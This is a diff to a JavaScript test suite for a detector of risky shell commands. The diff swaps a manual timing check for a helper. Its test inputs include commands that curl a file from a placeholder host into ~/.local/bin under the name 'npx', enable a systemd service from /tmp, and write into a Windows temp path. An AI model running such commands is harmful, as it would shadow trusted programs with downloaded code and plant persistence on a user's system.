@@ -8,6 +8,7 @@ import assert from "node:assert/strict";
 import fs from "node:fs";
 import os from "node:os";
 import path from "node:path";
+import { within } from "../testkit/timing.mjs";
 
 const TMP = fs.realpathSync.native(fs.mkdtempSync(path.join(os.tmpdir(), "ad-l7-host-")));
 after(() => fs.rmSync(TMP, { recursive: true, force: true, maxRetries: 30, retryDelay: 100 }));
@@ -171,8 +172,7 @@ test("review round 2: Windows spellings, git settings that run programs, setting
   for (const c of ["Set-Content C:\\Windows.\\Temp\\x hi", "systemctl enable --user /tmp/x.service", "rsync -a npx ~/.local/bin/", "cd ~/.local/bin && curl -sLo npx https://x"]) assert.equal(t(c), true, c);
   // The trigger stays linear on long copy/move text.
   for (const c of ["echo " + "cp ".repeat(21000), "mv a ".repeat(12000)]) {
-    const t0 = Date.now();
-    t(c);
-    assert.ok(Date.now() - t0 < 500, `${Date.now() - t0} ms`);
+    const r = within(500, () => t(c));
+    assert.ok(r.ok, r.note);
   }
 });
